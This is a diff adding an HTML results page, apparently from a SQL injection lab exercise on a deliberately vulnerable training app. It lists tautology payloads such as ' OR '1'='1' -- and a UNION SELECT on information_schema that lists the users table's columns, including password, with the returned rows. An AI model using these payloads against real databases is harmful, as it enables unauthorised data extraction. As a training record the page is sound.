@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SQL Injection Payload Results</title>
+    <!-- Bootstrap CSS -->
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0-alpha1/dist/css/bootstrap.min.css" rel="stylesheet">
+</head>
+<body>
+
+    <div class="container mt-5">
+        <h2>SQL Injection Payload Results</h2>
+        <table class="table table-bordered">
+            <thead class="thead-dark">
+                <tr>
+                    <th scope="col">Payload</th>
+                    <th scope="col">Result</th>
+                    <th scope="col">Status</th>
+                </tr>
+            </thead>
+            <tbody>
+                <!-- Payload 1 -->
+                <tr>
+                    <td>1</td>
+                    <td>First name: admin<br>Surname: admin</td>
+                    <td>Success</td>
+                </tr>
+                <tr>
+                    <td>2</td>
+                    <td>First name: Gordon<br>Surname: Brown</td>
+                    <td>Success</td>
+                </tr>
+                <tr>
+                    <td>' OR '1'='1' --</td>
+               <td> First name: admin<br>Surname: admin
+                  First name: Gordon<br>Surname: Brown
+                    First name: Hack<br>Surname: Me
+                 First name: Pablo<br>Surname: Picasso
+               First name: Bob<br>Surname: Smith</td>
+                    <td>Success</td>
+            
+                </tr>
+                <!-- Payload 2 -->
+                <tr>
+                    <td>' OR 'a'='a' --</td>
+                    <td> First name: admin<br>Surname: admin
+                        First name: Gordon<br>Surname: Brown
+                          First name: Hack<br>Surname: Me
+                       First name: Pablo<br>Surname: Picasso
+                     First name: Bob<br>Surname: Smith
+                   
+                    <td>Success</td>
+                </tr>
+                <!-- Payload 3 -->
+                <tr>
+                    <td>' UNION SELECT column_name, table_name FROM information_schema.columns WHERE table_name='users' --</td>
+                    <td>First name: user_id<br>Surname: users</td>
+                    <td>Success</td>
+                </tr>
+                <!-- Payload 4 -->
+                <tr>
+                    <td>' UNION SELECT column_name, table_name FROM information_schema.columns WHERE table_name='users' --</td>
+                    <td>First name: first_name<br>Surname: users</td>
+                    <td>Success</td>
+                </tr>
+                <!-- Payload 5 -->
+                <tr>
+                    <td>' UNION SELECT column_name, table_name FROM information_schema.columns WHERE table_name='users' --</td>
+                    <td>First name: last_name<br>Surname: users</td>
+                    <td>Success</td>
+                </tr>
+                <!-- Payload 6 -->
+                <tr>
+                    <td>' UNION SELECT column_name, table_name FROM information_schema.columns WHERE table_name='users' --</td>
+                    <td>First name: user<br>Surname: users</td>
+                    <td>Success</td>
+                </tr>
+                <!-- Payload 7 -->
+                <tr>
+                    <td>' UNION SELECT column_name, table_name FROM information_schema.columns WHERE table_name='users' --</td>
+                    <td>First name: password<br>Surname: users</td>
+                    <td>Success</td>
+                </tr>
+                <!-- Payload 8 -->
+                <tr>
+                    <td>' UNION SELECT column_name, table_name FROM information_schema.columns WHERE table_name='users' --</td>
+                    <td>First name: avatar<br>Surname: users</td>
+                    <td>Success</td>
+                </tr>
+                <!-- Payload 9 -->
+                <tr>
+                    <td>' UNION SELECT column_name, table_name FROM information_schema.columns WHERE table_name='users' --</td>
+                    <td>First name: last_login<br>Surname: users</td>
+                    <td>Success</td>
+                </tr>
+                <!-- Payload 10 -->
+                <tr>
+                    <td>' UNION SELECT column_name, table_name FROM information_schema.columns WHERE table_name='users' --</td>
+                    <td>First name: failed_login<br>Surname: users</td>
+                    <td>Success</td>
+                </tr>
+            </tbody>
+        </table>
+    </div>
+
+    <!-- Bootstrap JS -->
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0-alpha1/dist/js/bootstrap.bundle.min.js"></script>
+</body>
+</html>
